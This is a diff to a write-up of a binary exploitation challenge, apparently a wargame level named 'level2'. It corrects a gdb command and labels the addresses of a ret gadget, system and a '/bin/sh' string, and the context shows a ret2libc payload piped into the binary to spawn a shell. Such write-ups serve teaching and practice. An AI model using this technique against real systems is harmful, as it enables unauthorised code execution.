@@ -198,7 +198,7 @@ and inside the debugger
 
 ```bash
  start
- print info proc mappings
+ info proc mappings
 ```
 
 This returns something similar to:
@@ -240,11 +240,11 @@ Address used:
 
 Because the binary is compiled for the `elf32-i386` architecture, all memory addresses must be written in little-endian byte order.
 
-| Address | Little-Endian Representation |
-|---|---|
-| `0x0804853e` | `\x3e\x85\x04\x08` |
-| `0xb7e6b060` | `\x60\xb0\xe6\xb7` |
-| `0xb7f8cc58` | `\x58\xcc\xf8\xb7` |
+| Name | Address | Little-Endian Representation |
+|---|---|---|
+| `ret` in `<p>` | `0x0804853e` | `\x3e\x85\x04\x08` |
+| `system` | `0xb7e6b060` | `\x60\xb0\xe6\xb7` |
+| `/bin/sh/`| `0xb7f8cc58` | `\x58\xcc\xf8\xb7` |
 
 ---
 
@@ -288,6 +288,7 @@ payload = "A"*80 + ret + sys_addr + "JUNK" + sh_ptr; \
 sys.stdout.write(payload)'; cat) | ./level2
 ```
 
+After this you need to press enter (with or without input doesn't matter).
 ---
 
 ### Payload Breakdown
